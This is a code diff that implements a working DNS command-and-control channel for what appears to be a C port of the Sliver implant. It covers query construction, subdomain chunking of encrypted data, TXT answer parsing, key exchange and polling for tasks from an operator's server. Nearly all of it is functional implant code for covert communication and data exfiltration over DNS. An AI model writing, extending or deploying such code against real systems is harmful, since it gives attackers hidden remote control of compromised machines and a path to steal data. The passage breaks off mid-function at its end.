@@ -1,51 +1,913 @@
-/* src/transport/channel_dns.c - DNS C2 channel (POLL) - seam only.
+/* src/transport/channel_dns.c - DNS C2 channel (POLL) over UDP/TXT.
  *
- * Why this file exists at all: the scheduler (modes/) must never learn that a new
- * transport showed up, so the factory in channel.c needs a symbol to call. Keeping
- * the seam here means implementing DNS is "fill in this file", not "add a branch
- * in three places".
+ * Wire facts (verified against implant/sliver/transports/dnsclient and
+ * server/c2/dns.go; see docs/refactor/26-dns-wg-transport-plan.md):
  *
- * What is already true on the C side (verified against the Go implant):
- *   - the crypto/session layer is the same as HTTP C2: age key exchange
- *     (sliver_age_keyex_to_server_config) + CipherContext (gzip+Aead), and the
- *     downstream direction is signature checked exactly like the HTTP poll body
- *     (implant/sliver/cryptography CipherContext.Decrypt);
- *   - base32 is the encoder used for the query subdata, and the C port already
- *     matches util/encoders byte for byte (sliver_encoder_encode BASE32);
- *   - the dispatch seam is a POLL channel, so `poll()` in channel.h (batching) is
- *     what a DNS implementation should use; the scheduler needs no change.
+ *   query   : <base32(dnspb.DNSMessage) split into <=63 char labels>.<parent>
+ *   answer  : TXT record whose character-strings concatenate to base64(payload),
+ *             base64 being Sliver's custom alphabet (SLIVER_ENCODER_BASE64).
+ *             A-record answers only carry the CRC32 ack of the query, so the
+ *             client ignores them beyond "the server accepted the message".
  *
- * What is missing (see docs/refactor/26-dns-wg-transport-plan.md):
- *   - dnspb message framing (DNSMessage{ ID, Type, Size, ... } with
- *     SESSION_INIT / SESSION / POLL / CLEAR etc.),
- *   - subdomain splitting with the 254 byte budget and the per-query metadata
- *     (Type 2B, ID 4B, Start 4B, Stop 4B, Size 4B -> ~60 bytes of payload),
- *   - TXT (or AAAA when NoTXT) query construction and answer parsing,
- *   - resolver discovery (resolv.conf / system API) plus the worker fan-out.
+ * Message flow:
+ *   INIT            TXT  [32B peer pubkey digest][age key exchange]  (chunked;
+ *                        only the last chunk's answer is meaningful)
+ *   DATA_FROM_IMPLANT A  ciphertext chunks of one envelope
+ *   POLL            TXT  -> DNSMessage{MANIFEST, ID, Size}
+ *   DATA_TO_IMPLANT TXT  -> DNSMessage{Data} for [Start,Stop)
+ *   CLEAR           A    release the outgoing message
  *
- * Until those land, dialling a dns:// URL fails loudly: silently treating it as
- * another transport would look like a working build that never checks in.
+ * The session id is the low 24 bits of the message id (msgCount<<24 | sessionID),
+ * matching msgID()/nextMsgID() on the Go side. Envelope encryption is the same
+ * CipherContext as HTTP C2: upstream is bare nonce||AEAD, downstream is
+ * [74B minisign signature][nonce||AEAD] and must verify before use.
+ *
+ * Resolvers: the Go implant discovers the system resolver; this port needs the
+ * resolver handed to it explicitly for now - `dns://<parent>?resolvers=<ip>[:port]`
+ * (comma or space separated). Without it the dial fails with a clear reason
+ * instead of guessing.
  */
 #include "sliver/channel.h"
 
 #include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
 
+#include "sliver/config.h"
+#include "sliver/crypto.h"
+#include "sliver/dns_proto.h"
 #include "sliver/log.h"
+#include "sliver/platform.h"
+#include "sliver/transport.h"
+
+#define DNS_MAX_QNAME 512
+#define DNS_MAX_PACKET 1500
+#define DNS_MAX_CHUNKS 4096
+#define DNS_TXT_CHUNK_BYTES 182 /* the Go client's bytesPerTxt */
+#define DNS_DEFAULT_TIMEOUT_MS 3000
+#define DNS_RETRIES 2
+#define DNS_PROTO_MAX_RESPONSE (4u * 1024u * 1024u)
+
+typedef struct {
+  char parent[256]; /* normalised to ".example.com." like the Go client */
+  char resolver_host[128];
+  uint16_t resolver_port;
+  int timeout_ms;
+  uint32_t session_id; /* low 24 bits of every message id */
+  uint32_t msg_count;
+  unsigned char key[SLIVER_CHACHAPOLY_KEY_LEN];
+  sliver_socket_t *sock;
+  size_t subdata_space;
+  uint16_t txid;
+  int established;
+} dns_chan_t;
+
+/* --- DNS packet plumbing ------------------------------------------------- */
+static int dns_put_u16(unsigned char *p, uint16_t v) {
+  p[0] = (unsigned char)(v >> 8);
+  p[1] = (unsigned char)(v & 0xff);
+  return 2;
+}
+
+static uint16_t dns_get_u16(const unsigned char *p) {
+  return (uint16_t)(((uint16_t)p[0] << 8) | p[1]);
+}
+
+
+/* Builds a single-question query. qname is dotted and NUL terminated. */
+static int dns_build_query(unsigned char *out, size_t cap, size_t *out_len, uint16_t txid,
+                           const char *qname, uint16_t qtype) {
+  size_t used = 12;
+  const char *label = qname;
+
+  if (out == NULL || qname == NULL || cap < 16) {
+    return -1;
+  }
+  memset(out, 0, 12);
+  used = 0;
+  used += (size_t)dns_put_u16(out + used, txid);
+  used += (size_t)dns_put_u16(out + used, 0x0100); /* RD */
+  used += (size_t)dns_put_u16(out + used, 1);      /* QDCOUNT */
+  used += (size_t)dns_put_u16(out + used, 0);      /* ANCOUNT */
+  used += (size_t)dns_put_u16(out + used, 0);      /* NSCOUNT */
+  used += (size_t)dns_put_u16(out + used, 0);      /* ARCOUNT */
+
+  while (*label != '\0') {
+    const char *dot = strchr(label, '.');
+    size_t len = dot != NULL ? (size_t)(dot - label) : strlen(label);
+    if (len == 0) {
+      label = dot != NULL ? dot + 1 : label + len;
+      continue;
+    }
+    if (len > 63 || used + 1 + len + 5 > cap) {
+      return -1;
+    }
+    out[used++] = (unsigned char)len;
+    memcpy(out + used, label, len);
+    used += len;
+    if (dot == NULL) {
+      break;
+    }
+    label = dot + 1;
+  }
+  if (used + 5 > cap) {
+    return -1;
+  }
+  out[used++] = 0; /* root */
+  used += (size_t)dns_put_u16(out + used, qtype);
+  used += (size_t)dns_put_u16(out + used, 1); /* IN */
+  *out_len = used;
+  return 0;
+}
+
+/* Skips a (possibly compressed) name. */
+static int dns_skip_name(const unsigned char *pkt, size_t len, size_t *pos) {
+  size_t p = *pos;
+  for (;;) {
+    unsigned char c;
+    if (p >= len) {
+      return -1;
+    }
+    c = pkt[p];
+    if (c == 0) {
+      p++;
+      break;
+    }
+    if ((c & 0xc0) == 0xc0) {
+      if (p + 1 >= len) {
+        return -1;
+      }
+      p += 2;
+      break;
+    }
+    p += 1 + (size_t)c;
+  }
+  *pos = p;
+  return 0;
+}
+
+/* Extracts the TXT payload (all character-strings concatenated) or the 4 byte A
+ * payload. Returns 0 with *out_len set, -1 when the packet has no such answer. */
+static int dns_parse_answers(const unsigned char *pkt, size_t len, uint16_t want_type,
+                             unsigned char *out, size_t cap, size_t *out_len) {
+  size_t pos = 12;
+  uint16_t qdcount;
+  uint16_t ancount;
+  int found = 0;
+
+  if (len < 12 || out == NULL || out_len == NULL) {
+    return -1;
+  }
+  *out_len = 0;
+  qdcount = dns_get_u16(pkt + 4);
+  ancount = dns_get_u16(pkt + 6);
+  for (uint16_t i = 0; i < qdcount; ++i) {
+    if (dns_skip_name(pkt, len, &pos) != 0 || pos + 4 > len) {
+      return -1;
+    }
+    pos += 4;
+  }
+  for (uint16_t i = 0; i < ancount; ++i) {
+    uint16_t type;
+    uint16_t rdlength;
+    size_t rdata;
+    if (dns_skip_name(pkt, len, &pos) != 0 || pos + 10 > len) {
+      return -1;
+    }
+    type = dns_get_u16(pkt + pos);
+    rdlength = dns_get_u16(pkt + pos + 8);
+    rdata = pos + 10;
+    if (rdata + rdlength > len) {
+      return -1;
+    }
+    pos = rdata + rdlength;
+    if (type != want_type || found) {
+      continue;
+    }
+    if (type == 16) {
+      /* TXT: a sequence of length-prefixed strings. */
+      size_t p = rdata;
+      size_t used = 0;
+      while (p < rdata + rdlength) {
+        size_t n = pkt[p++];
+        if (p + n > rdata + rdlength || used + n > cap) {
+          return -1;
+        }
+        memcpy(out + used, pkt + p, n);
+        used += n;
+        p += n;
+      }
+      *out_len = used;
+      found = 1;
+    } else if (type == 1) {
+      if (rdlength != 4 || cap < 4) {
+        return -1;
+      }
+      memcpy(out, pkt + rdata, 4);
+      *out_len = 4;
+      found = 1;
+    }
+  }
+  return found ? 0 : -1;
+}
+
+/* --- message exchange ---------------------------------------------------- */
+static int dns_ask(dns_chan_t *d, const char *qname, uint16_t qtype, int want_payload,
+                   unsigned char *out, size_t cap, size_t *out_len) {
+  unsigned char query[DNS_MAX_QNAME];
+  unsigned char packet[DNS_MAX_PACKET];
+  size_t query_len = 0;
+  int attempt;
+
+  if (out_len != NULL) {
+    *out_len = 0;
+  }
+  d->txid = (uint16_t)(d->txid + 1);
+  if (dns_build_query(query, sizeof(query), &query_len, d->txid, qname, qtype) != 0) {
+    LOG_WARN("dns: query name too long (%u chars)", (unsigned)strlen(qname));
+    return -1;
+  }
+  for (attempt = 0; attempt <= DNS_RETRIES; ++attempt) {
+    long n;
+    if (sliver_socket_send(d->sock, query, query_len) < 0) {
+      LOG_WARN("dns: send failed");
+      return -1;
+    }
+    n = sliver_socket_recv(d->sock, packet, sizeof(packet));
+    if (n <= 0) {
+      continue; /* timeout: retry */
+    }
+    if (dns_get_u16(packet) != d->txid) {
+      continue; /* stale datagram */
+    }
+    if ((packet[3] & 0x0f) != 0) {
+      /* NXDOMAIN / SERVFAIL: the server rejected this message. */
+      LOG_WARN("dns: rcode %u", (unsigned)(packet[3] & 0x0f));
+      return -1;
+    }
+    if (!want_payload) {
+      /* The server acknowledged the message; intermediate INIT chunks and uploads
+       * carry no payload in the answer. */
+      return 0;
+    }
+    if (qtype == 16) {
+      unsigned char b64[DNS_MAX_PACKET];
+      size_t b64_len = 0;
+      unsigned char *decoded = NULL;
+      size_t decoded_len = 0;
+      if (dns_parse_answers(packet, (size_t)n, 16, b64, sizeof(b64), &b64_len) != 0) {
+        return -1;
+      }
+      if (sliver_encoder_decode(SLIVER_ENCODER_BASE64, b64, b64_len, &decoded, &decoded_len) !=
+          0) {
+        LOG_WARN("dns: TXT payload is not valid base64 (%u chars)", (unsigned)b64_len);
+        return -1;
+      }
+      if (decoded_len > cap) {
+        free(decoded);
+        return -1;
+      }
+      if (out != NULL) {
+        memcpy(out, decoded, decoded_len);
+      }
+      if (out_len != NULL) {
+        *out_len = decoded_len;
+      }
+      free(decoded);
+      return 0;
+    }
+    /* A answers: the checksum is informational (the Go client ignores it too). */
+    return dns_parse_answers(packet, (size_t)n, 1, out, cap, out_len);
+  }
+  return -1;
+}
+
+/* Splits `data` into subdomains so every encoded label set fits subdata_space. */
+static int dns_one_message(dns_chan_t *d, uint32_t type, uint32_t id, const unsigned char *data,
+                           size_t data_len, uint16_t qtype, int want_payload,
+                           unsigned char *last_resp, size_t last_cap, size_t *last_len) {
+  size_t start = 0;
+  if (last_len != NULL) {
+    *last_len = 0;
+  }
+  if (data_len == 0) {
+    sliver_dns_msg_t msg = {type, id, 0, 0, 0, NULL, 0};
+    sliver_buf_t raw;
+    unsigned char *enc = NULL;
+    size_t enc_len = 0;
+    char qname[DNS_MAX_QNAME];
+    size_t used;
+    sliver_buf_init(&raw);
+    if (sliver_dns_msg_encode(&raw, &msg) != 0 ||
+        sliver_encoder_encode(SLIVER_ENCODER_BASE32, raw.data, raw.len, &enc, &enc_len) != 0) {
+      sliver_buf_free(&raw);
+      return -1;
+    }
+    sliver_buf_free(&raw);
+    used = (size_t)snprintf(qname, sizeof(qname), "%.*s%s", (int)(enc_len > 63 ? 63 : enc_len),
+                            (const char *)enc, d->parent);
+    free(enc);
+    if (used >= sizeof(qname)) {
+      return -1;
+    }
+    return dns_ask(d, qname, qtype, want_payload, last_resp, last_cap, last_len);
+  }
+
+  while (start < data_len) {
+    size_t stop = start + (d->subdata_space * 5) / 8;
+    unsigned char *enc = NULL;
+    size_t enc_len = 0;
+    sliver_dns_msg_t msg;
+    sliver_buf_t raw;
+    char qname[DNS_MAX_QNAME];
+    size_t i;
+    int ok = 0;
+
+    if (stop > data_len) {
+      stop = data_len;
+    }
+    if (stop <= start) {
+      stop = start + 1;
+    }
+    /* Shrink until the base32 form fits the space the parent domain leaves. */
+    for (;;) {
+      msg.type = type;
+      msg.id = id;
+      msg.start = (uint32_t)start;
+      msg.stop = (uint32_t)stop;
+      msg.size = (uint32_t)data_len;
+      msg.data = data + start;
+      msg.data_len = stop - start;
+      sliver_buf_init(&raw);
+      enc = NULL;
+      enc_len = 0;
+      if (sliver_dns_msg_encode(&raw, &msg) != 0 ||
+          sliver_encoder_encode(SLIVER_ENCODER_BASE32, raw.data, raw.len, &enc, &enc_len) != 0) {
+        sliver_buf_free(&raw);
+        free(enc);
+        return -1;
+      }
+      sliver_buf_free(&raw);
+      if (enc_len <= d->subdata_space || stop == start + 1) {
+        ok = 1;
+        break;
+      }
+      free(enc);
+      enc = NULL;
+      stop--;
+    }
+    if (!ok) {
+      free(enc);
+      return -1;
+    }
+    /* 63 char labels, joined with '.', then the parent (which starts with '.'). */
+    qname[0] = '\0';
+    {
+      size_t used = 0;
+      for (i = 0; i < enc_len; i += 63) {
+        size_t take = enc_len - i < 63 ? enc_len - i : 63;
+        if (used + take + 2 >= sizeof(qname)) {
+          free(enc);
+          return -1;
+        }
+        if (i != 0) {
+          qname[used++] = '.';
+        }
+        memcpy(qname + used, enc + i, take);
+        used += take;
+      }
+      qname[used] = '\0';
+      if (used + strlen(d->parent) + 1 >= sizeof(qname)) {
+        free(enc);
+        return -1;
+      }
+      (void)snprintf(qname + used, sizeof(qname) - used, "%s", d->parent);
+    }
+    free(enc);
+    if (dns_ask(d, qname, qtype, stop >= data_len ? want_payload : 0, last_resp, last_cap,
+                last_len) != 0) {
+      return -1;
+    }
+    start = stop;
+  }
+  return 0;
+}
+
+/* --- session layer ------------------------------------------------------- */
+static int dns_establish(dns_chan_t *d) {
+  unsigned char key[SLIVER_CHACHAPOLY_KEY_LEN];
+  unsigned char *wrapped = NULL;
+  size_t wrapped_len = 0;
+  unsigned char resp[DNS_MAX_PACKET];
+  size_t resp_len = 0;
+  unsigned char *plain = NULL;
+  size_t plain_len = 0;
+  const char *pubkey;
+  uint32_t id;
+  int rc = -1;
+
+  if (sliver_random_bytes(key, sizeof(key)) != 0) {
+    return -1;
+  }
+  if (sliver_age_keyex_to_server_config(key, sizeof(key), &wrapped, &wrapped_len) != 0) {
+    LOG_WARN("dns: age key exchange failed (are the age secrets injected?)");
+    return -1;
+  }
+  id = (d->msg_count++ << 24) | d->session_id;
+  if (dns_one_message(d, SLIVER_DNS_INIT, id, wrapped, wrapped_len, 16, 1, resp, sizeof(resp),
+                      &resp_len) != 0) {
+    LOG_WARN("dns: session init query failed");
+    goto done;
+  }
+  if (resp_len < SLIVER_MINISIGN_RAW_SIG_LEN + SLIVER_CHACHAPOLY_NONCE_LEN +
+                     SLIVER_CHACHAPOLY_TAG_LEN) {
+    LOG_WARN("dns: session init reply too short (%u bytes)", (unsigned)resp_len);
+    goto done;
+  }
+  pubkey = sliver_config_secret(SLIVER_SECRET_MINISIGN_SERVER_PUBLIC_KEY);
+  if (pubkey == NULL || pubkey[0] == '\0' ||
+      sliver_minisign_raw_verify(pubkey, resp, resp + SLIVER_MINISIGN_RAW_SIG_LEN,
+                                 resp_len - SLIVER_MINISIGN_RAW_SIG_LEN) != 0) {
+    LOG_WARN("dns: session init reply signature invalid");
+    goto done;
+  }
+  if (sliver_cipher_decrypt(key, resp + SLIVER_MINISIGN_RAW_SIG_LEN,
+                            resp_len - SLIVER_MINISIGN_RAW_SIG_LEN, &plain, &plain_len) != 0 ||
+      plain_len < 4) {
+    LOG_WARN("dns: session init reply failed to decrypt");
+    goto done;
+  }
+  {
+    uint32_t sid = (uint32_t)plain[0];
+    sid |= (uint32_t)plain[1] << 8;
+    sid |= (uint32_t)plain[2] << 16;
+    sid |= (uint32_t)plain[3] << 24;
+    if ((sid & 0x00ffffffu) != d->session_id) {
+      LOG_WARN("dns: session init reply carried a different session id");
+      goto done;
+    }
+  }
+  memcpy(d->key, key, sizeof(key));
+  d->established = 1;
+  rc = 0;
+done:
+  free(wrapped);
+  free(plain);
+  return rc;
+}
+
+static int dns_send_envelope(dns_chan_t *d, const void *envelope, size_t len) {
+  unsigned char *cipher = NULL;
+  size_t cipher_len = 0;
+  uint32_t id;
+  int rc;
+
+  if (!d->established) {
+    return -1;
+  }
+  if (sliver_cipher_encrypt(d->key, envelope, len, &cipher, &cipher_len) != 0) {
+    return -1;
+  }
+  id = (d->msg_count++ << 24) | d->session_id;
+  rc = dns_one_message(d, SLIVER_DNS_DATA_FROM_IMPLANT, id, cipher, cipher_len, 1, 0, NULL, 0, NULL);
+  free(cipher);
+  return rc;
+}
+
+static int dns_recv_envelope(dns_chan_t *d, sliver_buf_t *env_out) {
+  unsigned char nonce[8];
+  unsigned char resp[DNS_MAX_PACKET];
+  size_t resp_len = 0;
+  sliver_dns_msg_t poll;
+  sliver_buf_t raw;
+  unsigned char *enc = NULL;
+  size_t enc_len = 0;
+  char qname[DNS_MAX_QNAME];
+  sliver_dns_msg_t manifest;
+
+  sliver_buf_init(env_out);
+  if (!d->established) {
+    return -1;
+  }
+  if (sliver_random_bytes(nonce, sizeof(nonce)) != 0) {
+    return -1;
+  }
+  /* POLL: one message, sent as a single TXT query. */
+  sliver_buf_init(&raw);
+  poll.type = SLIVER_DNS_POLL;
+  poll.id = d->session_id;
+  poll.start = 0;
+  poll.stop = 0;
+  poll.size = 0;
+  poll.data = nonce;
+  poll.data_len = sizeof(nonce);
+  if (sliver_dns_msg_encode(&raw, &poll) != 0 ||
+      sliver_encoder_encode(SLIVER_ENCODER_BASE32, raw.data, raw.len, &enc, &enc_len) != 0) {
+    sliver_buf_free(&raw);
+    return -1;
+  }
+  sliver_buf_free(&raw);
+  if (enc_len + strlen(d->parent) + 2 > sizeof(qname) || enc_len > 63) {
+    free(enc);
+    LOG_WARN("dns: poll message too long");
+    return -1;
+  }
+  (void)snprintf(qname, sizeof(qname), "%.*s%s", (int)enc_len, (const char *)enc, d->parent);
+  free(enc);
+  if (dns_ask(d, qname, 16, 1, resp, sizeof(resp), &resp_len) != 0) {
+    return -1;
+  }
+  if (sliver_dns_msg_decode(resp, resp_len, &manifest) != 0) {
+    LOG_WARN("dns: poll reply is not a DNSMessage");
+    return -1;
+  }
+  if (manifest.type != SLIVER_DNS_MANIFEST) {
+    LOG_WARN("dns: unexpected poll reply type %u", (unsigned)manifest.type);
+    return -1;
+  }
+  if (manifest.size == 0) {
+    return 1; /* idle */
+  }
+  if (manifest.size > DNS_PROTO_MAX_RESPONSE) {
+    LOG_WARN("dns: manifest too large (%u bytes)", (unsigned)manifest.size);
+    return -1;
+  }
+  {
+    unsigned char *blob = (unsigned char *)malloc(manifest.size);
+    size_t got = 0;
+    size_t start;
+    if (blob == NULL) {
+      return -1;
+    }
+    for (start = 0; start < manifest.size; start += DNS_TXT_CHUNK_BYTES) {
+      size_t stop = start + DNS_TXT_CHUNK_BYTES;
+      sliver_dns_msg_t req;
+      sliver_buf_t raw2;
+      unsigned char *enc2 = NULL;
+      size_t enc2_len = 0;
+      char qname2[DNS_MAX_QNAME];
+      size_t chunk_len = 0;
+      sliver_dns_msg_t chunk;
+      unsigned char chunk_resp[DNS_MAX_PACKET];
+      size_t chunk_resp_len = 0;
+
+      if (stop > manifest.size) {
+        stop = manifest.size;
+      }
+      req.type = SLIVER_DNS_DATA_TO_IMPLANT;
+      req.id = manifest.id;
+      req.start = (uint32_t)start;
+      req.stop = (uint32_t)stop;
+      req.size = 0;
+      req.data = NULL;
+      req.data_len = 0;
+      sliver_buf_init(&raw2);
+      if (sliver_dns_msg_encode(&raw2, &req) != 0 ||
+          sliver_encoder_encode(SLIVER_ENCODER_BASE32, raw2.data, raw2.len, &enc2, &enc2_len) != 0) {
+        sliver_buf_free(&raw2);
+        free(blob);
+        return -1;
+      }
+      sliver_buf_free(&raw2);
+      if (enc2_len + strlen(d->parent) + 2 > sizeof(qname2) || enc2_len > 63) {
+        free(enc2);
+        free(blob);
+        return -1;
+      }
+      (void)snprintf(qname2, sizeof(qname2), "%.*s%s", (int)enc2_len, (const char *)enc2,
+                     d->parent);
+      free(enc2);
+      if (dns_ask(d, qname2, 16, 1, chunk_resp, sizeof(chunk_resp), &chunk_resp_len) != 0 ||
+          sliver_dns_msg_decode(chunk_resp, chunk_resp_len, &chunk) != 0) {
+        LOG_WARN("dns: chunk %u failed", (unsigned)start);
+        free(blob);
+        return -1;
+      }
+      chunk_len = chunk.data_len;
+      if (chunk_len > stop - start) {
+        chunk_len = stop - start;
+      }
+      if (chunk_len != 0) {
+        memcpy(blob + start, chunk.data, chunk_len);
+      }
+      got += chunk_len;
+    }
+    if (got != manifest.size) {
+      LOG_WARN("dns: reassembled %u of %u bytes", (unsigned)got, (unsigned)manifest.size);
+      free(blob);
+      return -1;
+    }
+    /* Downstream carries the server's 74 byte minisign signature, exactly like
+     * the HTTP poll body: verify, then decrypt. */
+    {
+      const char *pubkey = sliver_config_secret(SLIVER_SECRET_MINISIGN_SERVER_PUBLIC_KEY);
+      unsigned char *env_data = NULL;
+      size_t env_len = 0;
+      int rc;
+      if (manifest.size <
+          SLIVER_MINISIGN_RAW_SIG_LEN + SLIVER_CHACHAPOLY_NONCE_LEN + SLIVER_CHACHAPOLY_TAG_LEN) {
+        free(blob);
+        return -1;
+      }
+      if (pubkey == NULL || pubkey[0] == '\0' ||
+          sliver_minisign_raw_verify(pubkey, blob, blob + SLIVER_MINISIGN_RAW_SIG_LEN,
+                                     manifest.size - SLIVER_MINISIGN_RAW_SIG_LEN) != 0) {
+        LOG_WARN("dns: envelope signature invalid");
+        free(blob);
+        return -1;
+      }
+      rc = sliver_cipher_decrypt(d->key, blob + SLIVER_MINISIGN_RAW_SIG_LEN,
+                                 manifest.size - SLIVER_MINISIGN_RAW_SIG_LEN, &env_data, &env_len);
+      free(blob);
+      if (rc != 0) {
+        LOG_WARN("dns: envelope failed to decrypt");
+        return -1;
+      }
+      env_out->data = env_data;
+      env_out->len = env_len;
+      env_out->cap = env_len;
+    }
+  }
+  /* CLEAR: release the outgoing message on the server (A query, ack ignored). */
+  {
+    unsigned char clear_nonce[8];
+    sliver_dns_msg_t clear_msg;
+    sliver_buf_t raw3;
+    unsigned char *enc3 = NULL;
+    size_t enc3_len = 0;
+    char qname3[DNS_MAX_QNAME];
+    if (sliver_random_bytes(clear_nonce, sizeof(clear_nonce)) == 0) {
+      clear_msg.type = SLIVER_DNS_CLEAR;
+      clear_msg.id = manifest.id;
+      clear_msg.start = 0;
+      clear_msg.stop = 0;
+      clear_msg.size = 0;
+      clear_msg.data = clear_nonce;
+      clear_msg.data_len = sizeof(clear_nonce);
+      sliver_buf_init(&raw3);
+      if (sliver_dns_msg_encode(&raw3, &clear_msg) == 0 &&
+          sliver_encoder_encode(SLIVER_ENCODER_BASE32, raw3.data, raw3.len, &enc3, &enc3_len) == 0 &&
+          enc3_len <= 63 && enc3_len + strlen(d->parent) + 2 <= sizeof(qname3)) {
+        (void)snprintf(qname3, sizeof(qname3), "%.*s%s", (int)enc3_len, (const char *)enc3,
+                       d->parent);
+        (void)dns_ask(d, qname3, 1, 0, NULL, 0, NULL);
+      }
+      sliver_buf_free(&raw3);
+      free(enc3);
+    }
+  }
+  return 0;
+}
+
+/* --- channel vtable ------------------------------------------------------ */
+static const char *dns_describe(sliver_channel_t *c) {
+  (void)c;
+  return "dns (udp/txt)";
+}
+
+static int dns_send_cb(sliver_channel_t *c, const void *envelope, size_t len) {
+  dns_chan_t *d = (dns_chan_t *)c->state;
+  return dns_send_envelope(d, envelope, len);
+}
+
+static int dns_recv_cb(sliver_channel_t *c, sliver_buf_t *env_out) {
+  dns_chan_t *d = (dns_chan_t *)c->state;
+  int rc = dns_recv_envelope(d, env_out);
+  /* Scheduler contract: -1 = nothing right now (keep looping). A transport
+   * failure also maps there; the poll/retry loop re-establishes on real errors. */
+  return rc == 1 ? -1 : rc;
+}
+
+static int dns_poll_cb(sliver_channel_t *c, const sliver_buf_t *out, size_t out_count,
+                       sliver_buf_t *in, size_t in_cap, size_t *in_count) {
+  (void)c;
+  (void)out;
+  (void)out_count;
+  (void)in;
+  (void)in_cap;
+  if (in_count != NULL) {
+    *in_count = 0;
+  }
+  return -1;
+}
+
+static void dns_close_cb(sliver_channel_t *c) {
+  dns_chan_t *d = (dns_chan_t *)c->state;
+  if (d == NULL) {
+    return;
+  }
+  if (d->sock != NULL) {
+    sliver_socket_close(d->sock);
+    d->sock = NULL;
+  }
+  d->established = 0;
+  sliver_secure_zero(d->key, sizeof(d->key));
+}
+
+/* --- dial ---------------------------------------------------------------- */
+/* Parses "dns://<parent>[?resolvers=ip[:port][,ip[:port]]][&timeout=ms]". */
+static int dns_parse_url(const char *url, dns_chan_t *d, char *err, size_t err_len) {
+  const char *p;
+  const char *q;
+  char host[256];
+  size_t host_len;
+
+  if (url == NULL || strncmp(url, "dns://", 6) != 0) {
+    (void)snprintf(err, err_len, "dns: bad C2 URL");
+    return -1;
+  }
+  p = url + 6;
+  q = strchr(p, '?');
+  host_len = q != NULL ? (size_t)(q - p) : strlen(p);
+  while (host_len > 0 && p[host_len - 1] == '/') {
+    host_len--;
+  }
+  if (host_len == 0 || host_len >= sizeof(host)) {
+    (void)snprintf(err, err_len, "dns: missing parent domain");
+    return -1;
+  }
+  memcpy(host, p, host_len);
+  host[host_len] = '\0';
+  /* Normalise like the Go client: ".parent." */
+  {
+    const char *trimmed = host;
+    while (*trimmed == '.') {
+      trimmed++;
+    }
+    if (*trimmed == '\0') {
+      (void)snprintf(err, err_len, "dns: empty parent domain");
+      return -1;
+    }
+    {
+      size_t n = strlen(trimmed);
+      while (n > 0 && trimmed[n - 1] == '.') {
+        n--;
+      }
+      if (n + 3 >= sizeof(d->parent)) {
+        (void)snprintf(err, err_len, "dns: parent domain too long");
+        return -1;
+      }
+      (void)snprintf(d->parent, sizeof(d->parent), ".%.*s.", (int)n, trimmed);
+    }
+  }
+
+  d->resolver_port = 53;
+  d->resolver_host[0] = '\0';
+  d->timeout_ms = DNS_DEFAULT_TIMEOUT_MS;
+  if (q != NULL) {
+    const char *resolvers = strstr(q, "resolvers=");
+    const char *timeout = strstr(q, "timeout=");
+    if (resolvers != NULL) {
+      const char *v = resolvers + strlen("resolvers=");
+      const char *end = v;
+      char entry[128];
+      size_t len;
+      while (*end != '\0' && *end != '&' && *end != ',' && *end != ' ') {
+        end++;
+      }
+      len = (size_t)(end - v);
+      if (len == 0 || len >= sizeof(entry)) {
+        (void)snprintf(err, err_len, "dns: bad resolvers parameter");
+        return -1;
+      }
+      memcpy(entry, v, len);
+      entry[len] = '\0';
+      {
+        char *colon = strrchr(entry, ':');
+        char *bracket = strchr(entry, ']');
+        if (colon != NULL && (bracket == NULL || colon > bracket)) {
+          *colon = '\0';
+          d->resolver_port = (uint16_t)strtoul(colon + 1, NULL, 10);
+        }
+      }
+      {
+        size_t hl = strlen(entry);
+        if (entry[0] == '[' && hl > 1 && entry[hl - 1] == ']') {
+          memmove(entry, entry + 1, hl - 2);
+          entry[hl - 2] = '\0';
+        }
+      }
+      if (entry[0] == '\0' || strlen(entry) >= sizeof(d->resolver_host)) {
+        (void)snprintf(err, err_len, "dns: bad resolver address");
+        return -1;
+      }
+      (void)snprintf(d->resolver_host, sizeof(d->resolver_host), "%s", entry);
+    }
+    if (timeout != NULL) {
+      /* Accept both "timeout=2000" (ms) and the Go duration form "timeout=2s". */
+      const char *v = timeout + strlen("timeout=");
+      long n = strtol(v, NULL, 10);
+      if (n > 0) {
+        int ms = (int)n;
+        if (v[strlen(v) - 1] == 's' || v[strlen(v) - 1] == 'S') {
+          if (n <= 60) {
+            ms = (int)(n * 1000);
+          } else if (n <= 60000) {
+            ms = (int)n; /* already milliseconds, e.g. "2000s" is nonsense: clamp */
+          }
+        }
+        if (ms > 0 && ms < 60000) {
+          d->timeout_ms = ms;
+        }
+      }
+    }
+  }
+  if (d->resolver_host[0] == '\0') {
+    (void)snprintf(err, err_len,
+                   "dns: no resolver configured (add ?resolvers=<ip>[:port]); system resolver "
+                   "discovery is not implemented yet");
+    return -1;
+  }
+  d->subdata_space = 254 - strlen(d->parent);
+  d->subdata_space -= 1 + d->subdata_space / 64;
+  if (d->subdata_space < 32) {
+    (void)snprintf(err, err_len, "dns: parent domain leaves too little subdata space");
+    return -1;
+  }
+  return 0;
+}
 
 int sliver_channel_dns_dial(const char *c2_url, const char *age_private_key,
                             const char *server_minisign_pubkey, sliver_channel_t **out,
                             char *err, size_t err_len) {
-  (void)age_private_key;
-  (void)server_minisign_pubkey;
-  if (out != NULL) {
-    *out = NULL;
+  sliver_channel_t *c;
+  dns_chan_t *d;
+  char errbuf[256];
+
+  if (out == NULL) {
+    return -1;
   }
-  LOG_WARN("dns: transport not implemented yet (dnspb wire + resolver discovery)");
-  if (err != NULL && err_len != 0) {
-    (void)snprintf(err, err_len,
-                   "dns: transport not implemented yet (%s) - see "
-                   "docs/refactor/26-dns-wg-transport-plan.md",
-                   c2_url != NULL ? c2_url : "dns://");
+  *out = NULL;
+  if (age_private_key == NULL || server_minisign_pubkey == NULL) {
+    if (err != NULL && err_len != 0) {
+      (void)snprintf(err, err_len, "%s", "dns: missing key material");
+    }
+    return -1;
   }
-  return -1;
+  c = (sliver_channel_t *)calloc(1, sizeof(*c));
+  d = (dns_chan_t *)calloc(1, sizeof(*d));
+  if (c == NULL || d == NULL) {
+    free(c);
+    free(d);
+    return -1;
+  }
+  errbuf[0] = '\0';
+  if (dns_parse_url(c2_url, d, errbuf, sizeof(errbuf)) != 0) {
+    free(c);
+    free(d);
+    if (err != NULL && err_len != 0) {
+      (void)snprintf(err, err_len, "%s", errbuf);
+    }
+    return -1;
+  }
+  /* 24 bit non-zero session id, like randomDNSSessionID(). */
+  {
+    unsigned char rnd[4];
+    if (sliver_random_bytes(rnd, sizeof(rnd)) != 0) {
+      free(c);
+      free(d);
+      return -1;
+    }
+    d->session_id = ((uint32_t)rnd[0] | ((uint32_t)rnd[1] << 8) | ((uint32_t)rnd[2] << 16)) &
